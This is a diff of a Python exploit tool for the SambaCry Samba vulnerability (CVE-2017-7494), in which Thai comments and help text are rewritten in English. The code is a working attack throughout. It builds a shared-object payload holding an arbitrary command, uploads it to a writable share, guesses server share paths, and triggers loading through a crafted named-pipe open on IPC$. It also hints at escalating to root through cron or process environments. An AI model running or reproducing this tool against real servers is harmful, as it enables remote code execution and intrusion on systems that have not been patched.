@@ -1,27 +1,28 @@
 #!/usr/bin/env python3
 """SambaCry - CVE-2017-7494 (Samba 3.5.0 - 4.6.3 arbitrary module load).
 
-samba เรียก ``is_known_pipename()`` เมื่อมีคนเปิด named pipe และเวอร์ชันที่ยัง
-ไม่แพตช์ไม่กรอง ``/`` ในชื่อ pipe -> ชื่อ pipe ถูกเอาไปใช้เป็น path ของ module
--> อัปโหลด ``.so`` ลง share ที่เขียนได้ แล้วสั่งเปิด pipe ด้วย absolute path
-ของไฟล์นั้น = smbd ``dlopen()`` และรัน constructor ในไฟล์ .so
+Samba calls ``is_known_pipename()`` when someone opens a named pipe, and
+unpatched versions do not filter ``/`` in the pipe name -> the pipe name is
+used as a module path -> upload a ``.so`` to a writable share, then open a pipe
+with the absolute path of that file = smbd ``dlopen()`` and runs the constructor
+inside the .so.
 
-เงื่อนไขที่ต้องครบ (พลาดข้อไหนไม่ทำงาน)
-  1. ต้องคุยด้วย SMB1 (SMB2/3 เจอ encryption / AlwaysEncrypt error)
-  2. tree ที่เปิด pipe ต้องเป็น ``IPC$`` (disk share ตอบ 0xc000003a)
-  3. path ต้องเป็น absolute ฝั่งเซิร์ฟเวอร์ เช่น ``/tmp/pwn.so``
-  4. ไฟล์ต้องถูกอัปโหลดไปอยู่ที่ path นั้นจริงผ่าน share
+All conditions are required (missing one makes it fail)
+  1. must speak SMB1 (SMB2/3 hits encryption / AlwaysEncrypt errors)
+  2. the tree used to open the pipe must be ``IPC$`` (a disk share returns 0xc000003a)
+  3. the path must be absolute on the server, e.g. ``/tmp/pwn.so``
+  4. the file must actually be uploaded to that path through the share
 
-ตัวอย่าง
--------
+Examples
+--------
 python tools/sambacry_cve_2017_7494.py --host 1.2.3.4 --list
 python tools/sambacry_cve_2017_7494.py --host 1.2.3.4 --build pwn.so --cmd "id > /tmp/id.txt"
 python tools/sambacry_cve_2017_7494.py --host 1.2.3.4 --share share --upload pwn.so --trigger /tmp/pwn.so
 python tools/sambacry_cve_2017_7494.py --host 1.2.3.4 --share share --upload pwn.so --guess pwn.so
 
-หมายเหตุ: payload ถูกโหลดใน smbd child ที่ drop สิทธิ์เป็น user ของ session
-(guest = nobody) ไม่ใช่ root ถ้าต้องอ่านไฟล์ของ root ให้มองช่องทางอื่นต่อ
-เช่น env ของ process, cron, หรือ service ที่รันเป็น root
+Note: the payload is loaded in an smbd child that drops to the session user
+(guest = nobody), not root. If you need to read root-owned files, look for
+another path such as process env, cron, or a service running as root.
 """
 
 import argparse
@@ -35,14 +36,14 @@ try:
     from impacket.smb import SMB, SessionError
     from impacket.smbconnection import SMBConnection
 except ImportError:
-    sys.exit("ต้องติดตั้ง impacket ก่อน: python -m pip install impacket")
+    sys.exit("impacket is required: python -m pip install impacket")
 
 try:
     sys.stdout.reconfigure(encoding="utf-8")
 except Exception:
     pass
 
-# share path ที่เจอบ่อยใน lab/docker (kor ใช้กับ --guess)
+# share paths common in lab/docker environments (used with --guess)
 GUESS_DIRS = [
     "/share", "/tmp", "/mnt", "/srv/samba/share", "/srv/share", "/home/share",
     "/var/share", "/opt/share", "/data/share", "/var/lib/samba/share",
@@ -53,7 +54,7 @@ GUESS_DIRS = [
 
 
 class RawPath(str):
-    """impacket แปลง '/' -> '\\\\' ใน nt_create_andx(); vulnerability ต้องใช้ '/'."""
+    """impacket rewrites '/' -> '\\\\' in nt_create_andx(); the vulnerability needs '/'."""
 
     def replace(self, old, new, *args, **kwargs):
         return self
@@ -105,7 +106,7 @@ def upload(host, share, local, remote, user="", password=""):
 
 
 def trigger(host, pipe_path, user="", password="", tree="IPC$"):
-    """เปิด named pipe บน IPC$ ด้วย absolute path ของ .so"""
+    """Open a named pipe on IPC$ using the absolute path of the .so"""
     s = SMB(host, host)
     s.set_timeout(10)
     try:
@@ -159,7 +160,7 @@ __attribute__((constructor)) static void pwn(void) {
 
 
 def build(out, command):
-    """สร้าง .so สำหรับ x86_64 linux (ใช้ gcc ถ้ามี, ไม่มีก็ใช้ ziglang)"""
+    """Build a .so for x86_64 linux (use gcc if available, otherwise ziglang)"""
     src = os.path.splitext(out)[0] + ".c"
     with open(src, "w", encoding="utf-8") as fh:
         fh.write(PAYLOAD_C % command.replace('"', '\\"'))
@@ -182,13 +183,13 @@ def main():
     ap.add_argument("--pass", dest="password", default="")
     ap.add_argument("--share", default="share")
     ap.add_argument("--list", action="store_true", help="fingerprint + list shares")
-    ap.add_argument("--build", metavar="OUT.SO", help="สร้าง payload .so")
-    ap.add_argument("--cmd", default="id > /tmp/id.txt", help="คำสั่งใน payload")
-    ap.add_argument("--upload", metavar="LOCAL.SO", help="อัปโหลด .so เข้า share")
-    ap.add_argument("--remote", default=None, help="ชื่อไฟล์ปลายทางใน share")
-    ap.add_argument("--trigger", metavar="ABS_PATH", help="path ฝั่งเซิร์ฟเวอร์ของ .so")
-    ap.add_argument("--guess", metavar="REMOTE_NAME", help="ไล่เดา path ของ share")
-    ap.add_argument("--marker", default="", help="ไฟล์ที่ payload สร้างใน share (ยืนยันผล)")
+    ap.add_argument("--build", metavar="OUT.SO", help="build the payload .so")
+    ap.add_argument("--cmd", default="id > /tmp/id.txt", help="command inside the payload")
+    ap.add_argument("--upload", metavar="LOCAL.SO", help="upload the .so into the share")
+    ap.add_argument("--remote", default=None, help="destination file name in the share")
+    ap.add_argument("--trigger", metavar="ABS_PATH", help="server-side path of the .so")
+    ap.add_argument("--guess", metavar="REMOTE_NAME", help="brute-force the share path")
+    ap.add_argument("--marker", default="", help="file the payload creates in the share (confirmation)")
     args = ap.parse_args()
 
     if args.list:
